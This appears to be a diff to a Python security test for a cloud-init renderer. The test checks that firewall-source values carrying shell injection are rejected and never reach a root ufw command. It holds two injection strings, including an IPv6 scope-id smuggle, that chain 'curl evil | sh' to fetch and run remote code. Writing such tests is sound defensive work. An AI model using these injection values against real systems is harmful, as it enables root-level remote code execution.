@@ -56,11 +56,14 @@ def test_cloud_init_ufw_closes_everything_but_the_default_ports():
 def test_cloud_init_drops_an_injection_in_the_firewall_source():
     """SECURITY: guacd_source flows from caller-staged args straight into a ROOT ``ufw allow from <src>``
     runcmd. A value with shell metacharacters must write NO allow (fail-closed), never execute at boot."""
-    evil = "1.2.3.4; curl http://evil/x | sh #"
-    rendered = render_cloud_init(username="op", ssh_public_key="ssh-ed25519 AAAAC3key", guacd_source=evil)
-    assert "curl http://evil" not in rendered       # the payload never reaches the runcmd
-    assert "ufw allow from" not in rendered          # an unsafe source writes NO allow at all (fail closed)
-    assert "ufw default deny incoming" in rendered   # the box still boots locked down
+    # The second is an IPv6 scope-id smuggle: ip_network PARSES it; the charset gate drops it.
+    for evil in ("1.2.3.4; curl http://evil/x | sh #", "::1%x;curl evil|sh;"):
+        rendered = render_cloud_init(username="op", ssh_public_key="ssh-ed25519 AAAAC3key", guacd_source=evil)
+        # Decisive: an unsafe source writes NO `ufw allow from` line at all, so there is nothing to inject
+        # into. The box still boots with default-deny incoming.
+        assert "ufw allow from" not in rendered
+        assert "evil" not in rendered
+        assert "ufw default deny incoming" in rendered
     # A clean IP/CIDR still opens normally — the validator passes real sources through unchanged.
     ok = render_cloud_init(username="op", ssh_public_key="ssh-ed25519 AAAAC3key", guacd_source="10.0.0.5/32")
     assert "ufw allow from 10.0.0.5/32 proto tcp to any port 22" in ok
